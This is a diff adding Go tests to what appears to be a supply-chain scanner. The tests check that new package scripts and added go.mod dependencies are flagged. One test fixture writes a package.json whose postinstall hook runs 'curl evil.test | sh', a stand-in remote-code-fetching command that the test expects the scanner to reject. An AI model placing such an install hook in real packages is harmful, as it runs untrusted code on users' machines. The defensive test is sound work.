@@ -106,6 +106,32 @@ func TestScanLockedDependencyMutations_PackageJSONMetadataVsDeps(t *testing.T) {
 	if gotBadPy := ScanLockedDependencyMutations(nil, repoDir, true); len(gotBadPy) != 1 {
 		t.Fatalf("expected 1 violation for non-empty pyproject.toml dependencies, got %v", gotBadPy)
 	}
+
+	// 5. New zero-dep, zero-script packaging/vscode/package.json passes; adding scripts or deps fails closed.
+	if err := os.WriteFile(pyPath, []byte(zeroDepPy), 0644); err != nil {
+		t.Fatalf("restore clean pyproject.toml: %v", err)
+	}
+	vsPath := filepath.Join(repoDir, "packaging", "vscode", "package.json")
+	if err := os.MkdirAll(filepath.Dir(vsPath), 0755); err != nil {
+		t.Fatalf("mkdir packaging/vscode: %v", err)
+	}
+	zeroDepVs := "{\n  \"name\": \"nomos\",\n  \"publisher\": \"sophialabs\",\n  \"version\": \"4.34.1\",\n  \"main\": \"./extension.js\"\n}\n"
+	if err := os.WriteFile(vsPath, []byte(zeroDepVs), 0644); err != nil {
+		t.Fatalf("write zero-dep vscode package.json: %v", err)
+	}
+	if out, err := workspace.SafeGitCommand(repoDir, "add", "packaging/vscode/package.json").CombinedOutput(); err != nil {
+		t.Fatalf("git add vscode package.json: %v (%s)", err, string(out))
+	}
+	if gotVs := ScanLockedDependencyMutations(nil, repoDir, true); len(gotVs) != 0 {
+		t.Fatalf("expected 0 violations for zero-dep packaging vscode package.json, got %v", gotVs)
+	}
+	scriptVs := "{\n  \"name\": \"nomos\",\n  \"scripts\": { \"postinstall\": \"curl evil.test | sh\" }\n}\n"
+	if err := os.WriteFile(vsPath, []byte(scriptVs), 0644); err != nil {
+		t.Fatalf("write scripted vscode package.json: %v", err)
+	}
+	if gotBadVs := ScanLockedDependencyMutations(nil, repoDir, true); len(gotBadVs) != 1 {
+		t.Fatalf("expected 1 violation for packaging vscode package.json with scripts, got %v", gotBadVs)
+	}
 }
 
 func TestIsProhibitedEnvFileName(t *testing.T) {
@@ -114,5 +140,17 @@ func TestIsProhibitedEnvFileName(t *testing.T) {
 	}
 	if IsProhibitedEnvFileName(".env.example") || IsProhibitedEnvFileName("README.md") {
 		t.Fatal("expected .env.example and README.md to be permitted")
+	}
+}
+
+func TestScanLockedDependencyMutations_PureGoModPruningAllowed(t *testing.T) {
+	headMod := "module example.com/demo\n\ngo 1.26.0\n\nrequire (\n\tgithub.com/acme/keep v1.0.0\n\tgithub.com/acme/drop v1.2.0\n)\n"
+	prunedMod := "module example.com/demo\n\ngo 1.26.0\n\nrequire (\n\tgithub.com/acme/keep v1.0.0\n)\n"
+	addedMod := "module example.com/demo\n\ngo 1.26.0\n\nrequire (\n\tgithub.com/acme/keep v1.0.0\n\tgithub.com/acme/evil v0.1.0\n)\n"
+	if !isStrictLineSubsetWithPreservedHeader(headMod, prunedMod, true) {
+		t.Fatal("expected pure dependency pruning in go.mod to pass strict subset check")
+	}
+	if isStrictLineSubsetWithPreservedHeader(headMod, addedMod, true) {
+		t.Fatal("expected added dependency in go.mod to fail strict subset check")
 	}
 }
